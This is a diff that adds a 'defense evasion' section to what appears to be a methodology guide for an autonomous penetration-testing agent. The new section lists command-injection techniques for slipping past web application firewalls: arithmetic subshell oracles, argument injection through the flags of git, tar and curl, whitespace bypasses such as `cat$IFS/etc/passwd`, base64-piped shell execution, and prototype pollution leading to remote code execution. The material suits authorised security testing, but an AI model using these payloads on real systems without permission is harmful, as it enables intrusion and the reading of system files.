@@ -152,6 +152,30 @@ When `repeat_request` returns `blocked_by_waf: true` or a `403 Forbidden` respon
 
 ## 4. Defense Evasion & Environment Nuances
 
+### Out-of-the-Box Thinking (XBOW Methodology)
+Top autonomous agents and elite bug bounty researchers do not rely on naive payload spraying (e.g. `; whoami`). Mature targets employ WAFs, input sanitization, and structured CLI wrappers. Think creatively and systematically:
+
+1. **Subshell Arithmetic Oracles (Deterministic Mathematical Proof)**:
+   - When command output is reflected in dynamic views, naive string canaries like `echo test` might be filtered or output-encoded.
+   - Inject arithmetic subshells: `$(echo $((7919*8191)))` or `` `expr 7919 \* 8191` ``.
+   - If `64864529` appears in the response body, it provides mathematically irrefutable proof of command substitution and code execution.
+
+2. **CLI Argument & Flag Injection (Direct `execve` Bypass)**:
+   - When parameters interface with system binaries (`git`, `tar`, `curl`, `wkhtmltopdf`, `soffice`, `pandoc`, `ffmpeg`), developers often invoke them via array-based execution (`subprocess.run(['git', 'archive', user_input])`), neutralizing shell delimiters (`;`, `|`, `&&`).
+   - Probe with CLI flags: `--help`, `--version`, `-o /dev/null`, `--config=...`, `--output=...`.
+   - If the response reflects CLI usage banners (`Usage: [OPTIONS]`, `unrecognized option`, `flag provided but not defined`), you have confirmed argument injection.
+   - Escalate to arbitrary file read/write or code execution via tool-specific dangerous flags (`git clone --upload-pack=...`, `curl -o ...`, `tar --checkpoint-action=exec=...`).
+
+3. **Whitespace & Delimiter Alternatives**:
+   - Shell Brace Expansion: `{echo,canary}` (no spaces required).
+   - Environment Separators: `||echo$IFS$9canary` or `cat$IFS/etc/passwd`.
+   - Line-break separators: `%0a` (newline) or `%09` (tab) before and after command strings.
+   - Base64 pipeline execution: `echo <base64>|base64 -d|sh`.
+
+4. **Server-Side Prototype Pollution (SSPP) to RCE**:
+   - In Node.js environments (Express, Fastify), injecting `__proto__` properties into JSON requests can pollute global prototypes.
+   - Sinks: Polluting `NODE_OPTIONS` (`--require /path/to/file`), `shell`, or `child_process.fork` options triggers RCE on subsequent process spawns.
+
 ### Filter Bypasses
 - **Whitespace Filters**: Use `$IFS`, `${IFS}`, tabs (`%09`), or redirection operators (`<`, `>`).
   Example: `cat$IFS/etc/passwd` or `echo$IFS$((94817*83719))`.
